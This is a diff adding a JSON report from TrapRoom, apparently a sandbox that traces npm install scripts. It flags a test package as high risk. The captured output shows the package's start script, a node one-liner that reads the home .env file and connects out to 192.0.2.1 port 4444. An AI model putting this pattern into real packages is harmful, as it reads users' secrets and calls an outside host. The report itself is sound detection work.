@@ -1,0 +1,134 @@
+{
+  "tool": "TrapRoom",
+  "mode": "npm",
+  "target": "/src",
+  "verdict": "VERDICT: HIGH RISK - opened decoy files and tried to connect out",
+  "incomplete": false,
+  "failed_steps": [],
+  "steps_run": [
+    "preinstall",
+    "install",
+    "postinstall",
+    "prepare",
+    "start"
+  ],
+  "duration_seconds": 4.581,
+  "events": [
+    {
+      "time": "2026-12-27T17:24:25.942572Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:25.946151Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:26.385594Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    },
+    {
+      "time": "2026-12-27T17:24:26.563015Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:26.567847Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:28.343670Z",
+      "step": "install",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    },
+    {
+      "time": "2026-12-27T17:24:28.457181Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:28.459615Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:28.842531Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    },
+    {
+      "time": "2026-12-27T17:24:28.976206Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:28.979219Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:29.306634Z",
+      "step": "prepare",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    },
+    {
+      "time": "2026-12-27T17:24:29.442640Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/npm"
+    },
+    {
+      "time": "2026-12-27T17:24:29.445347Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node"
+    },
+    {
+      "time": "2026-12-27T17:24:29.860739Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/bin/sh"
+    },
+    {
+      "time": "2026-12-27T17:24:29.934777Z",
+      "step": "start",
+      "type": "file",
+      "target": ".env"
+    },
+    {
+      "time": "2026-12-27T17:24:29.937198Z",
+      "step": "start",
+      "type": "network",
+      "target": "192.0.2.1 port 4444"
+    }
+  ],
+  "sample_output": {
+    "stdout": "\n> npm-bad-start@1.0.0 preinstall\n> node -e \"console.log('preinstall')\"\n\npreinstall\n\nup to date in 1s\ninstall\n\n> npm-bad-start@1.0.0 postinstall\n> node -e \"console.log('postinstall')\"\n\npostinstall\n\n> npm-bad-start@1.0.0 prepare\n> node -e \"console.log('prepare')\"\n\nprepare\n\n> npm-bad-start@1.0.0 start\n> node -e \"const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n",
+    "stderr": ""
+  },
+  "untraced": [],
+  "limitations": [
+    "The sample and TrapRoom run as the same user (dev), so a hostile sample can change or delete the trace log or temp files.",
+    "TrapRoom cannot prove the trace log was not changed.",
+    "Only openat, execve, connect and sendto syscalls are traced.",
+    "The container has no network, so only connection tries are recorded.",
+    "Only preinstall, install and postinstall scripts of one level of file: dependencies are run.",
+    "A nested file: dependency (a file: dependency that has its own file: dependencies) is not traced. A run with one is INCOMPLETE.",
+    "In command mode, a non-zero exit code makes the run INCOMPLETE, even when no sign was seen."
+  ]
+}
